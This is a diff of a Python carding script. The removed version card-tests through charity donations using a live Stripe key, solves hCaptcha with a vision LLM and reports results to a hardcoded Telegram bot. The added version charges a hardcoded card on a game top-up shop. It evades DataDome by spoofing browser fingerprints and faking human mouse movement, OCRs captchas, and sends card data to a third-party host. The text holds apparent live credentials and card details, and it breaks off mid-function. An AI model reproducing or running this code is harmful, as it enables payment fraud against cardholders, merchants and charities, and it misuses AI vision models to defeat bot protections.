@@ -1,1252 +1,1114 @@
 #!/usr/bin/env python3
-# ============================================================
-#  main.py — Beacon Forms Checker + hCaptcha Vision Solver
-#  v11 — Final async fix
-# ============================================================
+# -*- coding: utf-8 -*-
+"""
+SHOP2GAME — AUTO RUN (no manual input)
 
-import os
-import re
+Fix everything inside the file:
+    PLAYER_ID = "12485121334"
+    CARD      = "5332810073895526|04|2027|051"
+    ITEM      = Weekly Membership (2$)   -> item_id 7
+
+What it does:
+    1) opens a session (DataDome solved in a real browser, headless)
+    2) logs in with the Player ID
+    3) encrypts the card and calls /api/shop/pay/init for the WEEKLY item
+    4) prints the FULL payment response + every error token (error_fraud, ...)
+    5) if the site asks for image captcha -> reads it automatically (OCR) and retries
+    6) polls 3DS if needed
+    7) writes results.txt / payment_response.json and exits
+
+Install (Railway / any Linux):
+    pip install -r requirements.txt
+    playwright install chromium
+Run:
+    python shop2game_weekly.py
+"""
+
+import argparse
 import io
 import json
-import time
-import base64
+import os
 import random
-import binascii
-import argparse
-import asyncio
-import httpx
-from datetime import datetime
-from typing import List, Optional
+import re
+import sys
+import time
+import traceback
+import uuid
 
 import requests
 
-# ═══════════════════ CONFIG ═══════════════════
-BEACON_FORM_URL = "https://nationalemergenciestrust.beaconforms.com/form/07894983"
-BEACON_PORTAL_URL = (
-    "https://portal.beaconproducts.co.uk/v1/account/"
-    "nationalemergenciestrust/form/07894983"
-)
-STRIPE_PM_URL = "https://api.stripe.com/v1/payment_methods"
-STRIPE_PK = "pk_live_czbC8jKqHp2qvIxkSl5I115X"
-STRIPE_ACCT = "acct_1IJ40mLBfGBUI6Mo"
+# ============================================================
+#  FIXED VALUES (edit here if needed)
+# ============================================================
+PLAYER_ID = os.environ.get("PLAYER_ID", "12485121334").strip()
+CARD = os.environ.get("CARD", "5332810073895526|04|2027|051").strip()
+ITEM_ID = int(os.environ.get("ITEM_ID", "7"))          # 7 = Weekly Membership (2$)
+RUN_HEADLESS = os.environ.get("HEADLESS", "1").strip().lower() not in ("0", "false", "no")
 
-SESSION_FILE = "beacon_session.json"
-SCREENSHOT_DIR = "screenshots"
+# ============================================================
+#  ENDPOINTS / CONSTANTS
+# ============================================================
+HOME_URL = "https://shop2game.com/?language=ar&region=ME"
+LOGIN_URL = "https://shop2game.com/api/auth/player_id_login?region=ME&language=ar"
+BUY_URL = "https://shop2game.com/buy?app=100067&channel=230199&item=26781"
+PREFLIGHT_URL = "https://shop2game.com/api/preflight"
+PAY_URL = "https://shop2game.com/api/shop/pay/init?region=ME&language=ar"
+POLL_URL = "https://shop2game.com/api/shop/pay/poll?region=ME&language=ar"
+CAPTCHA_IMG_URL = "https://gop.captcha.garena.com/image?key={}"
+API_ENCRYPT_URL = "https://asianprozyy.us/encrypt/adyen"
 
-SHOT_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
-SHOT_CHAT_ID = "6843321125"
+UA = ("Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+      "(KHTML, like Gecko) Chrome/148.0.0.0 Mobile Safari/537.36")
 
-# Vision model (OpenAI-compatible)
-VISION_BASE_URL = os.environ.get("VISION_BASE_URL", "https://api.openai.com/")
-VISION_API_KEY = os.environ.get("VISION_API_KEY", "")
-VISION_MODEL = os.environ.get("VISION_MODEL", "gpt-4o-mini")
-VISION_MODEL_DETAIL = os.environ.get("VISION_MODEL_DETAIL", "")
+RSA_KEY = ("10001|9EE3CE9D20888B0E8D8BB509B891B16A412CB493760368D3F6FE4B853DA3F3EC"
+           "8CC349E14F15DEC520650CD03E770230AE6D29CC8A3231F9F5E5604D17E99043688BB0E"
+           "8FE0C29AAE8E604152445582A06F02DE7D8C0EAF0184DC1F922C7E11C2B803F2824FA9"
+           "3DCA8FF94E4F3D4716010CBA24A4DA2010969A704306E7B1B81A0349EEA32C251070B"
+           "0C7573229FD03476FA8D10546A30ED58A14B04E5AE8B56C762BEB787682B41D3B5C46"
+           "71E9F84C552DC2A2CD613B57FE40DB4AC68262D4A1BF250D811A67609F7FB66F9332B"
+           "DCA8BFEDEE9641E82A237189E3810D9963BA885332DF8894322696838E62C3D6E60B49"
+           "89033BD2EBF25EB6697CB84D53A2F9")
 
-FORM_ID = 34672
-ACCOUNT_ID = 26144
-GATEWAY_ID = 1783
-
-DEFAULT_PERSON = {
-    "name": {"first": "Wafa", "last": "Bro"},
-    "emails": [{"email": "wafabro9870@gmail.com"}],
-    "address": [{
-        "country_code": "US",
-        "country": "United States of America",
-        "address_line_one": "45",
-        "address_line_two": "46",
-        "address_line_three": "56",
-        "city": "Los Angeles",
-        "postal_code": "90011",
-        "region": "CA",
-    }],
-    "contact_preferences": ["Do not contact"],
-}
-DEFAULT_DONATION = {
-    "amount": {"value": 1.05, "currency": "GBP"},
-    "covered_fee_amount": {"value": 0.05, "currency": "GBP"},
-    "payment_method": ["Card"],
-}
-
-DUMMY_CARD = "4242424242424242|12|30|123"
-
-try:
-    from playwright.async_api import async_playwright
-    HAS_PLAYWRIGHT = True
-except ImportError:
-    async_playwright = None
-    HAS_PLAYWRIGHT = False
-
-
-# ═══════════════════ TELEGRAM HELPERS ═══════════════════
-async def tg_send_text(text: str):
-    try:
-        async with httpx.AsyncClient(timeout=30) as client:
-            await client.post(
-                f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendMessage",
-                data={"chat_id": SHOT_CHAT_ID, "text": text[:4000]},
-            )
-    except Exception:
-        pass
-
-async def tg_send_photo(path: str, caption: str = ""):
-    try:
-        async with httpx.AsyncClient(timeout=60) as client:
-            with open(path, "rb") as f:
-                await client.post(
-                    f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendPhoto",
-                    files={"photo": f},
-                    data={"chat_id": SHOT_CHAT_ID, "caption": caption[:1000]},
-                )
-    except Exception:
-        pass
-
-async def tg_send_document(path: str, caption: str = ""):
-    try:
-        async with httpx.AsyncClient(timeout=60) as client:
-            with open(path, "rb") as f:
-                await client.post(
-                    f"https://api.telegram.org/bot{SHOT_BOT_TOKEN}/sendDocument",
-                    files={"document": f},
-                    data={"chat_id": SHOT_CHAT_ID, "caption": caption[:1000]},
-                )
-    except Exception:
-        pass
-
-
-# ═══════════════════ HCAPTCHA VISION SOLVER ═══════════════════
-SYSTEM_PROMPT = (
-    "You classify hCaptcha image tiles.\n"
-    "You get ONE instruction sentence and 9 tiles numbered 0..8 in row-major order of a 3x3 grid.\n"
-    "Row 0 = 0,1,2 | Row 1 = 3,4,5 | Row 2 = 6,7,8.\n"
-    "The instruction changes every time: it can ask about animals, objects, colours, activities, "
-    "or about LETTERS / DIGITS / SYMBOLS written on the tiles, in any language. Read it literally "
-    "and apply exactly what it says to the actual tile contents.\n"
-    "For letter / digit / symbol instructions: decide by the exact character drawn on each tile "
-    "(check its shape, orientation and surrounding letters), ignore tiles that do not contain it, "
-    "and if several tiles show the target character pick all of them.\n"
-    "Reply with ONLY valid JSON, no markdown, no explanation: {\"tiles\": [indices]}\n"
-    "Pick ONLY the tiles that clearly match the instruction. If none match, return {\"tiles\": []}."
-)
-
-_DETAIL_HINTS = (
-    "letter", "letters", "character", "characters", "alphabet", "digit", "digits", "number", "numbers",
-    "symbol", "symbols", "word", "words", "حرف", "حروف", "أحرف", "رقم", "أرقام", "ارقام",
-    "رمز", "رموز", "كلمة", "كلمات", "lettre", "letras", "buchstabe", "букв", "цифр", "文字", "字母", "数字",
-)
-
-
-def _wants_detail(instruction: str) -> bool:
-    low = (instruction or "").lower()
-    return any(h in low for h in _DETAIL_HINTS)
-
-
-def _shrink(png: bytes, size: int = 160, quality: int = 80) -> bytes:
-    try:
-        from PIL import Image
-        im = Image.open(io.BytesIO(png)).convert("RGB")
-        im.thumbnail((size, size))
-        buf = io.BytesIO()
-        im.save(buf, format="JPEG", quality=quality)
-        return buf.getvalue()
-    except Exception:
-        return png
-
-
-def _parse_tiles(text: str) -> List[int]:
-    m = re.search(r"\{.*\}", text or "", re.S)
-    if m:
-        try:
-            data = json.loads(m.group(0))
-            raw = data.get("tiles", data if isinstance(data, list) else [])
-            out = sorted({int(t) for t in raw if 0 <= int(t) <= 8})
-            return out
-        except Exception:
-            pass
-    nums = re.findall(r"[0-8]", text or "")
-    return sorted({int(n) for n in nums})
-
-
-def pick_tiles(images: List[bytes], instruction: str, model: Optional[str] = None) -> List[int]:
-    if not images:
-        return []
-    if not VISION_API_KEY:
-        print("[hcaptcha] VISION_API_KEY not set", flush=True)
-        return []
-    detail = _wants_detail(instruction)
-    size, quality = (320, 88) if detail else (160, 80)
-    content = [{"type": "text", "text": f"INSTRUCTION: {instruction}\n\nTiles (row-major 3x3):"}]
-    for i, img in enumerate(images):
-        data = _shrink(img, size=size, quality=quality)
-        mime = "image/jpeg" if data[:2] == b"\xff\xd8" else "image/png"
-        content.append({"type": "text", "text": f"TILE {i}:"})
-        content.append({
-            "type": "image_url",
-            "image_url": {"url": f"data:{mime};base64,{base64.b64encode(data).decode()}"}
-        })
-    payload = {
-        "model": model or (VISION_MODEL_DETAIL if (detail and VISION_MODEL_DETAIL) else VISION_MODEL),
-        "messages": [
-            {"role": "system", "content": SYSTEM_PROMPT},
-            {"role": "user", "content": content},
-        ],
-        "temperature": 0,
-        "max_tokens": 64,
-    }
-    try:
-        r = requests.post(
-            VISION_BASE_URL.rstrip("/") + "/chat/completions",
-            headers={"Authorization": f"Bearer {VISION_API_KEY}", "Content-Type": "application/json"},
-            json=payload,
-            timeout=45,
-        )
-        r.raise_for_status()
-        msg = r.json()["choices"][0]["message"]["content"]
-        if isinstance(msg, list):
-            msg = "".join(p.get("text", "") for p in msg if isinstance(p, dict))
-        return _parse_tiles(msg)
-    except Exception as e:
-        print(f"[hcaptcha] vision error: {e}", flush=True)
-        return []
-
-
-CHALLENGE_SELS = [
-    'iframe[title="Main content of the hCaptcha challenge"]',
-    'iframe[title*="challenge" i]',
-    'iframe[src*="hcaptcha.com"][title*="hcaptcha" i]',
+ITEMS_LIST = [
+    {"id": 3,    "name": "530 Gems (5$)"},
+    {"id": 4,    "name": "1080 Gems (10$)"},
+    {"id": 5,    "name": "2200 Gems (20$)"},
+    {"id": 6,    "name": "5600 Gems (50$)"},
+    {"id": 7,    "name": "Weekly Membership (2$)"},
+    {"id": 8,    "name": "Monthly Membership (10$)"},
+    {"id": 3319, "name": "Boyah Pass (3$)"},
 ]
 
-JS_COLLECT_TILES = r"""
-() => {
-  const out = [];
-  for (const el of document.querySelectorAll('div,li,span,button,a,img')) {
-    const bg = getComputedStyle(el).backgroundImage || '';
-    const src = el.tagName === 'IMG' ? (el.currentSrc || el.src || '') : '';
-    const hasImg = bg.indexOf('data:image') !== -1 || src.indexOf('data:image') !== -1;
-    if (!hasImg) continue;
-    const r = el.getBoundingClientRect();
-    if (r.width < 45 || r.height < 45) continue;
-    out.push(el);
-  }
-  const tiles = out.filter(el => !out.some(o => o !== el && el.contains(o)));
-  const rects = tiles.map(el => el.getBoundingClientRect());
-  const order = tiles.map((_, i) => i).sort((a, b) => {
-    const A = rects[a], B = rects[b];
-    const ca = A.top + A.height / 2, cb = B.top + B.height / 2;
-    if (Math.abs(ca - cb) > A.height * 0.5) return ca - cb;
-    return (A.left + A.width / 2) - (B.left + B.width / 2);
-  });
-  const res = [];
-  order.forEach((idx, pos) => {
-    const el = tiles[idx];
-    el.setAttribute('data-zka-tile', String(pos));
-    const bg = getComputedStyle(el).backgroundImage || '';
-    const src = el.tagName === 'IMG' ? (el.currentSrc || el.src || '') : '';
-    const m = (bg.match(/url\("?(data:image\/[^"\)]+)/) || src.match(/^(data:image\/[^"\)]+)/) || [null, '']);
-    res.push({i: pos, data: m[1] || ''});
-  });
-  return res;
-}
-"""
-
-JS_FIND_PROMPT = r"""
-() => {
-  const sels = ['.prompt-text', '[class*="prompt"]', 'h2', 'h3', 'strong'];
-  for (const s of sels) {
-    for (const el of document.querySelectorAll(s)) {
-      const t = (el.textContent || '').trim();
-      if (t.length > 8 && t.length < 220) return t;
-    }
-  }
-  let best = '';
-  for (const el of document.querySelectorAll('div,p,span')) {
-    if (el.children.length) continue;
-    const t = (el.textContent || '').trim();
-    if (t.length > best.length && t.length < 220 && /[a-z\u0600-\u06FF]/i.test(t)) best = t;
-  }
-  return best;
-}
-"""
-
-JS_FIND_VERIFY = r"""
-() => {
-  document.querySelectorAll('[data-zka-verify]').forEach(e => e.removeAttribute('data-zka-verify'));
-  const words = ['verify', 'تحقق', 'verificar', 'vérifier', 'bestätigen', 'verifica', 'подтвердить', '确认', '確認'];
-  const cands = [...document.querySelectorAll('[role="button"], button, a')];
-  for (const el of cands) {
-    const t = (el.textContent || '').trim().toLowerCase();
-    if (words.includes(t)) { el.setAttribute('data-zka-verify', '1'); return true; }
-  }
-  const alt = document.querySelector('.button-submit, [data-cy="verify-button"]');
-  if (alt) { alt.setAttribute('data-zka-verify', '1'); return true; }
-  return false;
-}
-"""
+ITEM_NAME = next((it["name"] for it in ITEMS_LIST if it["id"] == ITEM_ID), str(ITEM_ID))
+RESULTS_FILE = "results.txt"
+PAYMENT_JSON_FILE = "payment_response.json"
 
 
-# ═══════════════════ HCAPTCHA DETECTION (async) ═══════════════════
-async def _challenge_iframe(page):
-    for sel in CHALLENGE_SELS:
-        try:
-            loc = page.locator(sel).first
-            cnt = await loc.count()
-            if cnt > 0:
-                return loc
-        except Exception:
-            continue
-    return None
+# ============================================================
+#  LOG
+# ============================================================
+class C:
+    G = '\033[92m'
+    R = '\033[91m'
+    Y = '\033[93m'
+    C = '\033[96m'
+    P = '\033[95m'
+    X = '\033[0m'
+    B = '\033[1m'
 
 
-async def _challenge_frame(page):
-    loc = await _challenge_iframe(page)
-    if loc is None:
+_ANSI = re.compile(r'\x1b\[[0-9;]*m')
+_LOG_LINES = []
+
+
+def log(msg=""):
+    text = str(msg)
+    print(text, flush=True)
+    _LOG_LINES.append(_ANSI.sub('', text))
+
+
+def save_log():
+    try:
+        with open(RESULTS_FILE, "a", encoding="utf-8") as f:
+            f.write("\n" + "=" * 60 + "\n")
+            f.write(time.strftime("[%Y-%m-%d %H:%M:%S]") + "\n")
+            f.write("\n".join(_LOG_LINES) + "\n")
+    except Exception:
+        pass
+
+
+def save_payment_json(resp, attempt, parsed):
+    try:
+        data = {
+            "time": time.strftime("%Y-%m-%d %H:%M:%S"),
+            "attempt": attempt,
+            "player_id": PLAYER_ID,
+            "item_id": ITEM_ID,
+            "item_name": ITEM_NAME,
+            "http_status": resp.status_code,
+            "raw": resp.text,
+            "json": parsed,
+        }
+        with open(PAYMENT_JSON_FILE, "w", encoding="utf-8") as f:
+            json.dump(data, f, ensure_ascii=False, indent=2)
+    except Exception:
+        pass
+
+
+# ============================================================
+#  OCR — image captcha
+# ============================================================
+_OCR_ENGINE = None
+
+
+def _clean_code(txt):
+    return re.sub(r'[^A-Za-z0-9]', '', txt or '').upper()
+
+
+def _ocr_ddddocr(img_bytes):
+    global _OCR_ENGINE
+    if _OCR_ENGINE is False:
         return None
     try:
-        handle = await loc.element_handle(timeout=800)
-        if handle is None:
-            return None
-        fr = await handle.content_frame()
-        return fr
-    except Exception:
+        if _OCR_ENGINE is None:
+            import ddddocr
+            _OCR_ENGINE = ddddocr.DdddOcr(show_ad=False)
+        txt = _clean_code(_OCR_ENGINE.classification(img_bytes))
+        return txt or None
+    except ImportError:
+        _OCR_ENGINE = False
+        log(f"{C.Y}   ddddocr not installed -> trying tesseract{C.X}")
+        return None
+    except Exception as e:
+        log(f"{C.Y}   ddddocr error: {e}{C.X}")
         return None
 
 
-async def _wait_challenge_frame(page, timeout: float = 15.0):
-    end = time.time() + timeout
-    while time.time() < end:
-        fr = await _challenge_frame(page)
-        if fr is not None:
-            try:
-                tiles = await fr.evaluate(JS_COLLECT_TILES)
-                if tiles:
-                    return fr
-            except Exception:
-                pass
-        await page.wait_for_timeout(120)
+def _ocr_tesseract(img_bytes):
+    try:
+        from PIL import Image
+        import pytesseract
+    except ImportError:
+        return None
+
+    if os.name == 'nt':
+        for p in (r"C:\Program Files\Tesseract-OCR\tesseract.exe",
+                  r"C:\Program Files (x86)\Tesseract-OCR\tesseract.exe"):
+            if os.path.exists(p):
+                pytesseract.pytesseract.tesseract_cmd = p
+                break
+
+    try:
+        im = Image.open(io.BytesIO(img_bytes)).convert('L')
+        w, h = im.size
+        im = im.resize((w * 3, h * 3), Image.LANCZOS)
+        im = im.point(lambda px: 255 if px > 150 else 0)
+        for psm in (7, 8, 13):
+            raw = pytesseract.image_to_string(
+                im,
+                config=f'--psm {psm} -c tessedit_char_whitelist=ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789')
+            txt = _clean_code(raw)
+            if len(txt) >= 4:
+                return txt
+    except Exception as e:
+        log(f"{C.Y}   tesseract error: {e}{C.X}")
     return None
 
 
-async def open_checkbox(page) -> bool:
-    sels = [
-        'iframe[title*="checkbox" i]',
-        'iframe[title*="hCaptcha" i]',
-        'iframe[src*="hcaptcha.com"]',
-    ]
-    for sel in sels:
+def ocr_captcha(img_bytes):
+    txt = _ocr_ddddocr(img_bytes)
+    if txt and len(txt) >= 4:
+        return txt[:6]
+    txt = _ocr_tesseract(img_bytes)
+    if txt and len(txt) >= 4:
+        return txt[:6]
+    return None
+
+
+# ============================================================
+#  Playwright browser helpers (DataDome challenge)
+# ============================================================
+def _load_playwright():
+    try:
+        from playwright.sync_api import sync_playwright
+        return sync_playwright
+    except ImportError:
+        log(f"{C.R}playwright not installed. Run: pip install playwright && playwright install chromium{C.X}")
+        return None
+
+
+def _new_browser(p, headless=True):
+    browser = p.chromium.launch(
+        headless=headless,
+        args=["--disable-blink-features=AutomationControlled",
+              "--disable-dev-shm-usage",
+              "--no-sandbox"])
+    ctx = browser.new_context(
+        user_agent=UA,
+        locale="ar-EG",
+        timezone_id="Africa/Cairo",
+        viewport={"width": 360, "height": 806},
+        is_mobile=True,
+        has_touch=True,
+    )
+    try:
+        ctx.add_init_script("""
+            Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
+            Object.defineProperty(navigator, 'languages', {get: () => ['ar-EG','ar','en-US','en']});
+            Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
+        """)
+    except Exception:
+        pass
+    return browser, ctx
+
+
+def _dd_cookie_from_ctx(ctx):
+    try:
+        for c in ctx.cookies():
+            if c.get("name") == "datadome" and c.get("value"):
+                return c["value"]
+    except Exception:
+        pass
+    return None
+
+
+def _human_click(page, x, y):
+    page.mouse.move(x - random.uniform(25, 70), y - random.uniform(25, 70))
+    time.sleep(random.uniform(0.08, 0.2))
+    for i in range(1, 12):
+        t = i / 12
+        page.mouse.move(
+            (x - 40) + (40 * t) + random.uniform(-1, 1),
+            (y - 40) + (40 * t) + random.uniform(-1, 1))
+        time.sleep(random.uniform(0.008, 0.025))
+    time.sleep(random.uniform(0.05, 0.15))
+    page.mouse.down()
+    time.sleep(random.uniform(0.05, 0.12))
+    page.mouse.up()
+
+
+def _human_drag(page, sx, sy, ex, ey, duration=None):
+    duration = duration or random.uniform(0.7, 1.3)
+    page.mouse.move(sx - random.uniform(10, 30), sy - random.uniform(5, 15))
+    time.sleep(random.uniform(0.1, 0.2))
+    page.mouse.move(sx, sy)
+    time.sleep(random.uniform(0.1, 0.25))
+    page.mouse.down()
+    time.sleep(random.uniform(0.08, 0.2))
+
+    steps = random.randint(18, 28)
+    for i in range(1, steps + 1):
+        t = i / steps
+        ease = t * t * (3 - 2 * t)
+        x = sx + (ex - sx) * ease + random.uniform(-1.2, 1.2)
+        y = sy + (ey - sy) * t + random.uniform(-1.5, 1.5)
+        page.mouse.move(x, y)
+        time.sleep(duration / steps * random.uniform(0.7, 1.3))
+
+    page.mouse.move(ex + random.uniform(0, 2), ey)
+    time.sleep(random.uniform(0.15, 0.35))
+    page.mouse.up()
+
+
+def _visible_locators(frame, selector):
+    try:
+        loc = frame.locator(selector)
+        n = loc.count()
+    except Exception:
+        return []
+    out = []
+    for i in range(min(n, 4)):
+        el = loc.nth(i)
         try:
-            loc = page.locator(sel).first
-            if await loc.count() == 0:
+            if not el.is_visible():
                 continue
-            handle = await loc.element_handle(timeout=800)
-            if handle is None:
-                continue
-            fr = await handle.content_frame()
-            if fr is None:
-                continue
-            box = fr.locator("#checkbox")
-            if await box.count() > 0:
-                await box.first.click(timeout=4000)
-                return True
+            box = el.bounding_box()
+            if box and box["width"] >= 8 and box["height"] >= 8:
+                out.append((el, box))
         except Exception:
             continue
-    return False
-
-
-async def _collect(frame):
-    raw = await frame.evaluate(JS_COLLECT_TILES) or []
-    images, indices = [], []
-    for item in raw:
-        data = item.get("data") or ""
-        if "," in data:
-            try:
-                images.append(base64.b64decode(data.split(",", 1)[1]))
-                indices.append(item["i"])
-                continue
-            except (binascii.Error, ValueError):
-                pass
-        try:
-            el = frame.locator(f'[data-zka-tile="{item["i"]}"]').first
-            images.append(await el.screenshot(timeout=4000))
-            indices.append(item["i"])
-        except Exception:
-            pass
-    return images, indices
-
-
-async def _boxes(frame, indices):
-    out = {}
-    for i in indices:
-        try:
-            b = await frame.locator(f'[data-zka-tile="{i}"]').first.bounding_box()
-            if b:
-                out[i] = b
-        except Exception:
-            pass
     return out
 
 
-async def _click_at(page, box):
-    x = box["x"] + box["width"] * random.uniform(0.35, 0.65)
-    y = box["y"] + box["height"] * random.uniform(0.35, 0.65)
-    await page.mouse.move(x, y, steps=random.randint(5, 11))
-    await page.wait_for_timeout(random.randint(20, 70))
-    await page.mouse.down()
-    await page.wait_for_timeout(random.randint(20, 50))
-    await page.mouse.up()
-    await page.wait_for_timeout(random.randint(60, 160))
+SLIDER_SELECTORS = (
+    'input[type="range"]',
+    '[role="slider"]',
+    '[class*="slider" i]',
+    '[id*="slider" i]',
+    '[class*="handle" i]',
+    '[class*="knob" i]',
+    '[class*="thumb" i]',
+    '[class*="puzzle" i]',
+)
+CHECKBOX_SELECTORS = (
+    'input[type="checkbox"]',
+    '[role="checkbox"]',
+    '[class*="checkbox" i]',
+    '[class*="check" i]',
+)
+HOLD_SELECTORS = (
+    '[class*="hold" i]',
+    '[id*="hold" i]',
+)
 
 
-async def _done(page) -> bool:
-    loc = await _challenge_iframe(page)
-    if loc is None:
-        return True
-    try:
-        return not await loc.is_visible()
-    except Exception:
-        return True
+def _drag_slider(page, box, track):
+    sx = box["x"] + box["width"] / 2
+    sy = box["y"] + box["height"] / 2
+    ex = track["x"] + track["width"] - box["width"] / 2 - random.uniform(2, 6)
+    if ex <= sx + 20:
+        ex = sx + max(track["width"], box["width"] * 4)
+    ey = sy + random.uniform(-2, 2)
+    _human_drag(page, sx, sy, ex, ey)
 
 
-async def solve_hcaptcha_async(page, max_rounds: int = 5,
-                                auto_open: bool = True,
-                                settle: float = 1.0) -> bool:
-    def _log(m):
-        print(m, flush=True)
-
-    if auto_open:
-        cf = await _challenge_frame(page)
-        if cf is None:
-            await page.wait_for_timeout(300)
-            try:
-                await open_checkbox(page)
-            except Exception:
-                pass
-
-    for round_no in range(1, max_rounds + 1):
-        frame = await _wait_challenge_frame(page, timeout=15 if round_no == 1 else 8)
-        if frame is None:
-            if await _done(page):
-                _log("[hcaptcha] solved (no challenge shown)")
-                return True
-            _log("[hcaptcha] challenge frame not found")
-            return False
-
-        try:
-            prompt = (await frame.evaluate(JS_FIND_PROMPT) or "").strip()
-        except Exception:
-            prompt = ""
-        if not prompt:
-            _log("[hcaptcha] prompt not found, retrying")
-            await page.wait_for_timeout(500)
+def _solve_frame(page, frame):
+    for sel in SLIDER_SELECTORS:
+        found = _visible_locators(frame, sel)
+        if not found:
             continue
-
+        el, box = found[0]
+        track = box
         try:
-            images, indices = await _collect(frame)
-        except Exception as e:
-            _log(f"[hcaptcha] collect err: {e}")
-            await page.wait_for_timeout(400)
-            continue
-
-        if len(images) < 4:
-            _log(f"[hcaptcha] only {len(images)} tiles, retrying")
-            await page.wait_for_timeout(400)
-            continue
-
-        picked = await asyncio.to_thread(pick_tiles, images, prompt)
-        chosen = sorted(set(indices[p] for p in picked if 0 <= p < len(indices)))
-        _log(f"[hcaptcha] round {round_no}: prompt={prompt!r} -> tiles={chosen}")
-
-        boxes = await _boxes(frame, chosen)
-        for i in chosen:
-            if i in boxes:
-                await _click_at(page, boxes[i])
-
-        await page.wait_for_timeout(random.randint(150, 350))
-
-        try:
-            has_btn = await frame.evaluate(JS_FIND_VERIFY)
-            if has_btn:
-                btn = frame.locator('[data-zka-verify="1"]').first
-                b = await btn.bounding_box()
-                if b:
-                    await _click_at(page, b)
-                else:
-                    await btn.click(timeout=3000)
+            pb = el.evaluate(
+                "(el)=>{const p=el.parentElement||el;const r=p.getBoundingClientRect();"
+                "return {x:r.x,y:r.y,width:r.width,height:r.height};}")
+            if pb and pb.get("width", 0) >= box["width"] and pb.get("width", 0) <= 900:
+                track = pb
         except Exception:
             pass
-
-        await page.wait_for_timeout(int(settle * 1000))
-
-        if await _done(page):
-            _log("[hcaptcha] solved")
+        try:
+            _drag_slider(page, box, track)
             return True
+        except Exception:
+            continue
 
-        await page.wait_for_timeout(random.randint(400, 900))
+    for sel in HOLD_SELECTORS:
+        found = _visible_locators(frame, sel)
+        if not found:
+            continue
+        _, box = found[0]
+        cx = box["x"] + box["width"] / 2
+        cy = box["y"] + box["height"] / 2
+        try:
+            page.mouse.move(cx, cy)
+            time.sleep(random.uniform(0.1, 0.2))
+            page.mouse.down()
+            time.sleep(random.uniform(2.2, 3.6))
+            page.mouse.up()
+            return True
+        except Exception:
+            continue
 
-    _log("[hcaptcha] failed after all rounds")
+    for sel in CHECKBOX_SELECTORS:
+        found = _visible_locators(frame, sel)
+        if not found:
+            continue
+        _, box = found[0]
+        try:
+            _human_click(page, box["x"] + box["width"] / 2,
+                         box["y"] + box["height"] / 2)
+            return True
+        except Exception:
+            continue
     return False
 
 
-# ═══════════════════ SESSION CLASS ═══════════════════
-class BeaconSession:
-    def __init__(self, jwt: str, submission_id: str, hcaptcha_token: str,
-                 fingerprint: str, person: dict = None, donation: dict = None,
-                 gateway_id: int = GATEWAY_ID):
-        self.jwt = jwt
-        self.submission_id = submission_id
-        self.hcaptcha_token = hcaptcha_token
-        self.fingerprint = fingerprint
-        self.person = person or DEFAULT_PERSON
-        self.donation = donation or DEFAULT_DONATION
-        self.gateway_id = gateway_id
-        self.jwt_iat = None
-        self.jwt_exp = None
-        self.captcha_ts = time.time()
-        self._parse_jwt()
-
-    def _parse_jwt(self):
-        try:
-            payload = self.jwt.split(".")[1]
-            payload += "=" * (-len(payload) % 4)
-            d = json.loads(base64.urlsafe_b64decode(payload))
-            self.jwt_iat = d.get("iat")
-            self.jwt_exp = d.get("exp")
-        except Exception:
-            pass
-
-    def jwt_valid(self) -> bool:
-        if not self.jwt_exp:
-            return False
-        return time.time() < self.jwt_exp - 60
-
-    def captcha_valid(self, max_age=280) -> bool:
-        return (time.time() - self.captcha_ts) < max_age
-
-    def to_dict(self) -> dict:
-        return {
-            "jwt": self.jwt, "submission_id": self.submission_id,
-            "hcaptcha_token": self.hcaptcha_token, "fingerprint": self.fingerprint,
-            "person": self.person, "donation": self.donation,
-            "gateway_id": self.gateway_id,
-            "jwt_iat": self.jwt_iat, "jwt_exp": self.jwt_exp,
-            "captcha_ts": self.captcha_ts,
-        }
-
-    @classmethod
-    def from_dict(cls, d: dict) -> "BeaconSession":
-        s = cls(jwt=d["jwt"], submission_id=d["submission_id"],
-                hcaptcha_token=d["hcaptcha_token"], fingerprint=d["fingerprint"],
-                person=d.get("person", DEFAULT_PERSON),
-                donation=d.get("donation", DEFAULT_DONATION),
-                gateway_id=d.get("gateway_id", GATEWAY_ID))
-        s.jwt_iat = d.get("jwt_iat")
-        s.jwt_exp = d.get("jwt_exp")
-        s.captcha_ts = d.get("captcha_ts", time.time())
-        return s
-
-
-# ═══════════════════ CLASSIFY ═══════════════════
-def classify_beacon(status_code: int, body_text: str) -> dict:
-    low = (body_text or "").lower()
+def _generic_drag_frame(page, frame):
+    """Last resort: drag across the challenge iframe (slider track is usually near the bottom)."""
     try:
-        j = json.loads(body_text)
+        fb = frame.frame_element().bounding_box()
     except Exception:
-        j = {}
-    if j.get("success") or j.get("charge_id") or '"status":"succeeded"' in low:
-        return {"status": "CHARGE", "message": "CHARGE 1.05 GBP", "raw": body_text[:300]}
-    if "insufficient" in low:
-        return {"status": "LIVE", "message": "INSUFFICIENT_FUNDS", "raw": body_text[:300]}
-    if any(k in low for k in ["3ds", "authentication_required", "requires_action", "challenge"]):
-        return {"status": "OTP_REQUIRED", "message": "3DS_REQUIRED", "raw": body_text[:300]}
-    if any(k in low for k in ["declined", "do not honor", "card_declined", "generic_decline"]):
-        return {"status": "DECLINED", "message": "DECLINED", "raw": body_text[:300]}
-    return {"status": "ERROR", "message": (body_text or f"HTTP {status_code}")[:200], "raw": body_text[:300]}
-
-
-# ═══════════════════ CHECKER ═══════════════════
-class BeaconChecker:
-    def __init__(self, session: BeaconSession, proxy: str = None):
-        self.session = session
-        self.client = httpx.Client(timeout=40, headers={
-            "user-agent": (
-                "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
-                "(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36"
-            ),
-        })
-        self.proxy = proxy
-
-    def _tokenize_stripe(self, cc: str, mm: str, yy: str, cvv: str):
-        addr = self.session.person["address"][0]
-        name = self.session.person["name"]
-        data = {
-            "type": "card",
-            "billing_details[name]": f'{name["first"]} {name["last"]}',
-            "billing_details[address][line1]": addr["address_line_one"],
-            "billing_details[address][line2]": addr.get("address_line_two", ""),
-            "billing_details[address][city]": addr["city"].strip(),
-            "billing_details[address][postal_code]": addr["postal_code"],
-            "billing_details[address][country]": addr["country_code"],
